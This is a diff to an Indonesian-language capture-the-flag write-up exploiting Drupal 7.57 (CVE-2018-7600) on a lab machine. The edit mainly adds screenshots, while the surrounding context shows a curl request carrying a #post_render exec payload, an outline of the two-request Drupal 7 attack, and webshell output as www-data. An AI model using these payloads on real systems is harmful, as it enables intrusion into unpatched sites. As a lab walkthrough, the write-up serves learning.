@@ -101,6 +101,10 @@ Ada empat hal yang menonjol:
 - `55913` itu `rpc.statd` (RPC #100024), kebuka karena `rpcbind` dengerin. Port-nya dinamis dan cuma ketahuan lewat `rpcinfo`.
 - Judul halamannya masih `192.168.226.134`, alamat tempat image ini dibangun. Mismatch itu dari mesinnya sendiri, bukan redirect.
 
+Port 80 menyajikan situs Drupal:
+
+<img src="chinese-web.png" alt="Situs Drupal di port 80 pada 192.168.1.7" width="100%">
+
 ## 3. Drupal 7.57 jadi RCE
 
 `/CHANGELOG.txt` nyebutin versi persisnya:
@@ -120,6 +124,8 @@ Drupal 7.56, 2017-06-21
 Drupal 7.55, 2017-06-07
 ```
 
+<img src="changelog.png" alt="Drupal 7.57 di CHANGELOG.txt" width="100%">
+
 Patch CVE-2018-7600 baru masuk di 7.58, jadi 7.57 itu rilis 7.x terakhir yang rentan.
 
 Request yang sering dicomot dari PoC publik (`element_parents=account/mail/%23value&ajax_form=1&_wrapper_format=drupal_ajax`) itu jalur Drupal 8. Kalau ditembak ke mesin ini, hasilnya cuma form register:
@@ -129,9 +135,9 @@ Request yang sering dicomot dari PoC publik (`element_parents=account/mail/%23va
 └─$ curl -s -X POST "http://192.168.1.7/?q=user/register&element_parents=account%2Fmail%2F%23value&ajax_form=1&_wrapper_format=drupal_ajax" \
   --data "form_id=user_register_form&_drupal_ajax=1&mail[#post_render][]=exec&mail[#type]=markup&mail[#markup]=id" -o /dev/null -w "%{http_code} %{size_download}\n"
 200 8466
-
-(8466 byte HTML, tanpa output perintah)
 ```
+
+Dua angka itu dari `-w`: HTTP 200 dan 8466 byte HTML, tanpa output perintah.
 
 Drupal 7 butuh dua request. Request pertama nyuntik render array yang bawa `#post_render` ke form `user_pass`. Request kedua minta endpoint AJAX file nge-render subtree `name/#value`, dan callback-nya jalan.
 
@@ -201,6 +207,8 @@ uid=33(www-data) gid=33(www-data) groups=33(www-data)
 chinese
 ```
 
+<img src="webshell-http.png" alt="Webshell menjalankan id sebagai www-data lewat HTTP" width="100%">
+
 Folder web juga nyimpen hint bawaan mesinnya:
 
 ```bash
@@ -213,7 +221,11 @@ Folder web juga nyimpen hint bawaan mesinnya:
 3. Once you gain web access, look for path to root.
 ```
 
+<img src="hint-web.png" alt="hint.txt di web root berisi jalur yang dimaksud" width="100%">
+
 Itu jalur yang dimaksud pembuatnya: brute force login, install module dari archive, dapat eksekusi PHP. CVE-nya nyampe ke shell `www-data` yang sama cuma pakai dua request, jadi langkah login-nya gak pernah kejadian.
+
+<img src="login-web.png" alt="Halaman login Drupal yang dimaksud hint" width="100%">
 
 Flag user ada di sebelah web root:
 
